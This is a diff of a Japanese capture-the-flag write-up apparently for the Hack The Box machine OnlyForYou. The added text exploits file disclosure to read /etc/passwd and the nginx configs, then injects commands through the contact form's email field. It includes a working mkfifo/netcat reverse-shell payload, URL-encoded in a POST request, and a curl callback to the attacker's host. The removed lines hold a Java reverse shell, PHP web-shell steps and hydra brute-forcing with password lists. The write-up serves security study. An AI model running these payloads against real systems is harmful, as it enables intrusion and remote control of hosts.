@@ -101,7 +101,8 @@ def download():
     return send_file(filename, as_attachment=True)
 ```
 
-burpsuiteでPOSTを編集すると、想定通りにファイルをゲットできた。
+### LFIで情報を取得
+burpsuiteでPOSTを編集すると、/etc/passwdが想定通りにファイルをゲットできた。
 
 ```request
 POST /download HTTP/1.1
@@ -172,203 +173,212 @@ _laurel:x:996:996::/var/log/laurel:/bin/false
 
 ```
 
+nginxの設定ファイルも取得してみる。
+
+https://medium.com/adrixus/beginners-guide-to-nginx-configuration-files-527fcd6d5efd
+> **Server Configuration**
+> - **_/etc/nginx_**: The NGINX configuration directory. All of the Nginx configuration files reside here.
+> - **_/etc/nginx/nginx.conf_**: The main NGINX configuration file. This can be modified to make changes to the NGINX global configuration.
+>- **_/etc/nginx/sites-available/_**: The directory where per-site “server blocks” can be stored. NGINX will not use the configuration files found in this directory unless they are linked to the sites-enabled directory (see below). Typically, all server block configuration is done in this directory, and then enabled by linking to the other directory.
+>- **_/etc/nginx/sites-enabled/_**: The directory where enabled per-site “server blocks” are stored. Typically, these are created by linking to configuration files found in the sites-available directory.
+>- **_/etc/nginx/snippets_**: This directory contains configuration fragments that can be included elsewhere in the NGINX configuration. Potentially repeatable configuration segments are good candidates for refactoring into snippets.
+
+
+```/etc/nginx/sites-available/default 
+server {
+    listen 80;
+    return 301 http://only4you.htb$request_uri;
+}
+
+server {
+	listen 80;
+	server_name only4you.htb;
+
+	location / {
+                include proxy_params;
+                proxy_pass http://unix:/var/www/only4you.htb/only4you.sock;
+	}
+}
+
+server {
+	listen 80;
+	server_name beta.only4you.htb;
+
+        location / {
+                include proxy_params;
+                proxy_pass http://unix:/var/www/beta.only4you.htb/beta.sock;
+        }
+}
+
+```
+
+```/etc/nginx/sites-enabled/default
+server {
+    listen 80;
+    return 301 http://only4you.htb$request_uri;
+}
+
+server {
+	listen 80;
+	server_name only4you.htb;
+
+	location / {
+                include proxy_params;
+                proxy_pass http://unix:/var/www/only4you.htb/only4you.sock;
+	}
+}
+
+server {
+	listen 80;
+	server_name beta.only4you.htb;
+
+        location / {
+                include proxy_params;
+                proxy_pass http://unix:/var/www/beta.only4you.htb/beta.sock;
+        }
+}
+
+```
+
+### コマンドインジェクションを突く
+
+/var/www/only4you.htb/以下にもbetaと同じようにサービスがある。
+/var/www/only4you.htb/app.py, /var/www/only4you.htb/form.pyを取得してみる
+
+トップページ以下のコンタクトのメールアドレスのドメイン部分に、
+コマンドインジェクションの脆弱性がある。
+
+```form
+      for domain in domains:                                                      
+          result = run([f"dig txt {domain}"], shell=True, stdout=PIPE)
+```
+
 
 
 ```
-/etc/nginx/nginx.conf
-```
-
-```
-HTTP/1.1 200 OK
-Server: nginx/1.18.0 (Ubuntu)
-Date: Tue, 15 Aug 2023 07:18:12 GMT
-Content-Type: application/octet-stream
-Content-Length: 1490
+POST / HTTP/1.1
+Host: only4you.htb
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 97
+Origin: http://only4you.htb
 Connection: close
-Content-Disposition: attachment; filename=nginx.conf
-Last-Modified: Mon, 04 Feb 2019 15:52:23 GMT
-Cache-Control: no-cache
-ETag: "1549295543.0-1490-1416431590"
+Referer: http://only4you.htb/
+Cookie: session=eyJfZmxhc2hlcyI6W3siIHQiOlsiZGFuZ2VyIiwiWW91IGFyZSBub3QgYXV0aG9yaXplZCEiXX1dfQ.ZNsp1A.I4KGKeqGJZ4JU1ymvvcv0sokmkk
+Upgrade-Insecure-Requests: 1
 
-user www-data;
-worker_processes auto;
-pid /run/nginx.pid;
-include /etc/nginx/modules-enabled/*.conf;
-
-events {
-	worker_connections 768;
-	# multi_accept on;
-}
-
-http {
-
-	##
-	# Basic Settings
-	##
-
-	sendfile on;
-	tcp_nopush on;
-	tcp_nodelay on;
-	keepalive_timeout 65;
-	types_hash_max_size 2048;
-	# server_tokens off;
-
-	# server_names_hash_bucket_size 64;
-	# server_name_in_redirect off;
-
-	include /etc/nginx/mime.types;
-	default_type application/octet-stream;
-
-	##
-	# SSL Settings
-	##
-
-	ssl_protocols TLSv1 TLSv1.1 TLSv1.2 TLSv1.3; # Dropping SSLv3, ref: POODLE
-	ssl_prefer_server_ciphers on;
-
-	##
-	# Logging Settings
-	##
-
-	access_log /var/log/nginx/access.log;
-	error_log /var/log/nginx/error.log;
-
-	##
-	# Gzip Settings
-	##
-
-	gzip on;
-
-	# gzip_vary on;
-	# gzip_proxied any;
-	# gzip_comp_level 6;
-	# gzip_buffers 16 8k;
-	# gzip_http_version 1.1;
-	# gzip_types text/plain text/css application/json application/javascript text/xml application/xml application/xml+rss text/javascript;
-
-	##
-	# Virtual Host Configs
-	##
-
-	include /etc/nginx/conf.d/*.conf;
-	include /etc/nginx/sites-enabled/*;
-}
-
-
-#mail {
-#	# See sample authentication script at:
-#	# http://wiki.nginx.org/ImapAuthenticateWithApachePhpScript
-# 
-#	# auth_http localhost/auth.php;
-#	# pop3_capabilities "TOP" "USER";
-#	# imap_capabilities "IMAP4rev1" "UIDPLUS";
-# 
-#	server {
-#		listen     localhost:110;
-#		protocol   pop3;
-#		proxy      on;
-#	}
-# 
-#	server {
-#		listen     localhost:143;
-#		protocol   imap;
-#		proxy      on;
-#	}
-#}
-
+name=myname&email=myemail%40example.com|curl+http%3a//10.10.14.16&subject=subject&message=message
 ```
 
-
-
-
-
-
-
-
-
-### ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
-```text
-username: admin '#
-password: tekitou
+サーバからローカルに、curlが実行できた。
 ```
-
-### ブラウザにログインして、それっぽいID/PWで試し見る
-#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
-
+┌──(kali㉿kali)-[~/htb/onlyforyou/extr/top]
+└─$ nc -lnvp 80                                                                                                                                                                    1 ⨯
+listening on [any] 80 ...
+connect to [10.10.14.16] from (UNKNOWN) [10.10.11.210] 47758
+GET / HTTP/1.1
+Host: 10.10.14.16
+User-Agent: curl/7.68.0
+Accept: */*
 ```
-┌──(kali㉿kali)-[~/htb/markup]
-└─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
-Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
-
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-11-22 09:05:29
-[DATA] max 16 tasks per 1 server, overall 16 tasks, 50 login tries (l:5/p:10), ~4 tries per task
-[DATA] attacking http-post-form://10.129.95.225:80/:username=^USER^&password=^PASS^:Wrong Credentials
-[80][http-post-form] host: 10.129.95.225   login: admin   password: password
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-11-22 09:05:35
-
-```
-
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-### ソフトバージョンをもとに、github等で脆弱性まとめがないか
-
-### mfsconsole関連で攻撃方法がないか調べてみる。
 
 ## Foothold
-### Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
 
+リバースシェルは下記サイトで生成して、使うとうまくいった。
+https://www.revshells.com/
 
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
+```local
+nc -lvnp 4242
 ```
 
+```
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bash -i 2>&1|nc 10.10.14.16 4242 >/tmp/f
 
-### phpのリバースシェル
-#PHP の #Reverseshell は
-```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
 
-上記ファイルのIP/portを自身のIPと適当なポートにして
-アップロードする。
+POST / HTTP/1.1
+Host: only4you.htb
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 197
+Origin: http://only4you.htb
+Connection: close
+Referer: http://only4you.htb/
+Cookie: session=eyJfZmxhc2hlcyI6W3siIHQiOlsiZGFuZ2VyIiwiWW91IGFyZSBub3QgYXV0aG9yaXplZCEiXX1dfQ.ZNsp1A.I4KGKeqGJZ4JU1ymvvcv0sokmkk
+Upgrade-Insecure-Requests: 1
 
-Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
+name=myname&email=myemail%40example.com|rm%20%2Ftmp%2Ff%3Bmkfifo%20%2Ftmp%2Ff%3Bcat%20%2Ftmp%2Ff%7Cbash%20-i%202%3E%261%7Cnc%2010.10.14.16%204242%20%3E%2Ftmp%2Ff&subject=subject&message=message
+```
 
 ### 使いやすいシェル
 
 ```
 python3 -c'import pty;pty.spawn("/bin/bash")'
 ```
+
+
+```
+www-data@only4you:~$ id
+id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
+www-data@only4you:~$ env
+env
+SERVER_SOFTWARE=gunicorn/20.0.4
+PWD=/var/www
+LOGNAME=www-data
+HOME=/var/www
+LANG=en_US.UTF-8
+INVOCATION_ID=2e8311118c614b4c9b192e458a396613
+USER=www-data
+SHLVL=2
+JOURNAL_STREAM=9:38339
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+OLDPWD=/var/www/only4you.htb
+_=/usr/bin/env
+
+www-data@only4you:~$ netstat -ntlp   
+netstat -ntlp
+Active Internet connections (only servers)
+Proto Recv-Q Send-Q Local Address           Foreign Address         State       PID/Program name    
+tcp        0      0 127.0.0.1:3306          0.0.0.0:*               LISTEN      -                   
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      1027/nginx: worker  
+tcp        0      0 127.0.0.53:53           0.0.0.0:*               LISTEN      -                   
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      -                   
+tcp        0      0 127.0.0.1:3000          0.0.0.0:*               LISTEN      -                   
+tcp        0      0 127.0.0.1:8001          0.0.0.0:*               LISTEN      -                   
+tcp        0      0 127.0.0.1:33060         0.0.0.0:*               LISTEN      -                   
+tcp6       0      0 127.0.0.1:7474          :::*                    LISTEN      -                   
+tcp6       0      0 :::22                   :::*                    LISTEN      -                   
+tcp6       0      0 127.0.0.1:7687          :::*                    LISTEN      -                   
+www-data@only4you:~$ 
+
+```
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 ## 管理者権限を取得
 
